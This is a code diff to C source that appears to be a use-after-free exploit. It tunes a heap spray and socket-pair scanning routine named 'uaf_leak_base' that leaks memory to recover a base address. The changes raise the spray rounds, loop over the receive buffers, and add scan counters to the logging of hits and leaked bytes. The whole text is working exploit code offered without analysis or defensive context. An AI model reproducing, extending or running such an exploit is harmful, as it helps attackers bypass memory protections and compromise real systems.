@@ -16,12 +16,13 @@
 #define NSPK   32
 #define L512   0xb0
 #define L1K    0x140
-#define ROUNDS 16
+#define ROUNDS 40
 #define ROUNDS_OUTER 4
 #define V      0x41
 #define P(...) do { char _b[160]; int _n = snprintf(_b, sizeof _b, __VA_ARGS__); if (_n > 0) write(1, _b, _n < (int)sizeof _b ? _n : (int)sizeof _b); } while (0)
 
 static int s5[NSPK][2], s1[NSPK][2];
+static long g_scan;
 
 static void onsig_die(int s)
 {
@@ -70,10 +71,11 @@ static int scan_one(int fd, unsigned char *out, int *off)
 {
 	unsigned char b[L1K];
 	int n, k;
-	n = recv(fd, b, L1K, MSG_DONTWAIT);
-	if (n <= 0) return 0;
-	for (k = 0; k < n; k++)
-		if (b[k] != V) { *off = k; memcpy(out, b, n); return n; }
+	while ((n = recv(fd, b, L1K, MSG_DONTWAIT)) > 0) {
+		g_scan++;
+		for (k = 0; k < n; k++)
+			if (b[k] != V) { *off = k; memcpy(out, b, n); return n; }
+	}
 	return 0;
 }
 
@@ -125,7 +127,8 @@ static int one_round(int *hit, int *hitoff, unsigned char *out, int *hitlen)
 			pthread_join(th, NULL);
 		_exit(0);
 	}
-	for (r = 0; r < ROUNDS; r++) { spray_put(); usleep(400); }
+	usleep(400);
+	for (r = 0; r < ROUNDS; r++) { spray_put(); usleep(300); }
 	for (r = 0; r < 100; r++) {
 		if (waitpid(p, NULL, WNOHANG) == p) break;
 		usleep(10000);
@@ -133,6 +136,7 @@ static int one_round(int *hit, int *hitoff, unsigned char *out, int *hitlen)
 	kill(p, SIGKILL);
 	waitpid(p, NULL, 0);
 
+	g_scan = 0;
 	for (i = 0; i < NSPK; i++) {
 		n = scan_one(s5[i][1], out, hitoff);
 		if (n) { *hit = i; *hitlen = n; return 1; }
@@ -163,7 +167,7 @@ uint64_t uaf_leak_base(void)
 		P("98260: round %d\n", r);
 		o = one_round(&hit, &ho, out, &hl);
 		if (o < 0) { P("98260: fork %s\n", strerror(errno)); break; }
-		if (!o) { P("98260: r%d no hit\n", r); continue; }
+		if (!o) { P("98260: r%d no hit scan=%ld\n", r, g_scan); continue; }
 		P("98260: r%d HIT q=%d len=0x%x %s off=0x%x\n",
 		  r, hit, hl, o == 1 ? "512" : "1k", ho);
 		dump(out, hl, ho);
